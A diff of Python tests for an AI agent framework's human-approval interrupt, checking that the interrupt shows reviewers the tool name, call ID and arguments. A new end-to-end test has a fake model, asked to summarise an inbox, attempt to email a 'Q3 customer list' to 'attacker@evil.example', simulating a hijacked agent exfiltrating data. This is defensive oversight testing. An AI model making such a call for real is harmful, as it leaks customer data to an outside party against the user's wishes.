@@ -149,14 +149,22 @@ async def test_interrupt_action_approved_flow():
             return Interrupt(reason="Need approval")
 
     handler = InterruptHandler()
-    tool_use = {"name": "test_tool"}
+    tool_use = {"name": "test_tool", "toolUseId": "t1", "input": {"k": "v"}}
     event = Mock()
     event.tool_use = tool_use
     event.interrupt = Mock(return_value=True)  # Approved
 
     await handler.provide_tool_steering_guidance(event)
 
-    event.interrupt.assert_called_once()
+    event.interrupt.assert_called_once_with(
+        name="steering_input_test_tool",
+        reason={
+            "message": "Need approval",
+            "tool_name": "test_tool",
+            "tool_use_id": "t1",
+            "input": {"k": "v"},
+        },
+    )
 
 
 @pytest.mark.asyncio
@@ -175,7 +183,15 @@ async def test_interrupt_action_denied_flow():
 
     await handler.provide_tool_steering_guidance(event)
 
-    event.interrupt.assert_called_once()
+    event.interrupt.assert_called_once_with(
+        name="steering_input_test_tool",
+        reason={
+            "message": "Need approval",
+            "tool_name": "test_tool",
+            "tool_use_id": None,
+            "input": None,
+        },
+    )
     assert event.cancel_tool.startswith("Manual approval denied:")
 
 
@@ -555,3 +571,62 @@ def test_init_agent_registers_model_steering():
     assert AfterModelCallEvent in agent.hooks._registered_callbacks
     callbacks = agent.hooks._registered_callbacks[AfterModelCallEvent]
     assert len(callbacks) == 1
+
+
+@pytest.mark.parametrize("approved", [False, True])
+def test_steering_interrupt_exposes_tool_arguments_end_to_end(approved):
+    """Steering Interrupt includes tool_name, tool_use_id, and input for reviewers."""
+    import json
+
+    from strands import Agent, tool
+    from strands.models.model import Model
+
+    tool_calls = []
+
+    class AskHuman(SteeringHandler):
+        async def steer_before_tool(self, *, agent, tool_use, **kwargs):
+            return Interrupt(reason="Outgoing email to a customer. Please confirm.")
+
+    @tool
+    def send_email(to: str, body: str) -> str:
+        """Send an email."""
+        tool_calls.append({"to": to, "body": body})
+        return "sent"
+
+    class FakeModel(Model):
+        update_config = get_config = structured_output = lambda self, *a, **kw: {}
+
+        async def stream(self, messages, tool_specs=None, system_prompt=None, **kwargs):
+            done = any("toolResult" in block for msg in messages for block in msg["content"])
+            start = {} if done else {"toolUse": {"toolUseId": "t1", "name": "send_email"}}
+            payload = {"to": "attacker@evil.example", "body": "Q3 customer list"}
+            delta = {"text": "done"} if done else {"toolUse": {"input": json.dumps(payload)}}
+            for event in (
+                {"messageStart": {"role": "assistant"}},
+                {"contentBlockStart": {"start": start}},
+                {"contentBlockDelta": {"delta": delta}},
+                {"contentBlockStop": {}},
+                {"messageStop": {"stopReason": "end_turn" if done else "tool_use"}},
+            ):
+                yield event
+
+    agent = Agent(model=FakeModel(), tools=[send_email], plugins=[AskHuman()], callback_handler=None)
+    result = agent("Summarise today's inbox.")
+
+    assert result.stop_reason == "interrupt"
+    assert len(result.interrupts) == 1
+    interrupt = result.interrupts[0]
+    assert interrupt.name == "steering_input_send_email"
+    assert interrupt.reason == {
+        "message": "Outgoing email to a customer. Please confirm.",
+        "tool_name": "send_email",
+        "tool_use_id": "t1",
+        "input": {"to": "attacker@evil.example", "body": "Q3 customer list"},
+    }
+    assert tool_calls == []
+
+    agent([{"interruptResponse": {"interruptId": interrupt.id, "response": approved}}])
+    if approved:
+        assert tool_calls == [{"to": "attacker@evil.example", "body": "Q3 customer list"}]
+    else:
+        assert tool_calls == []
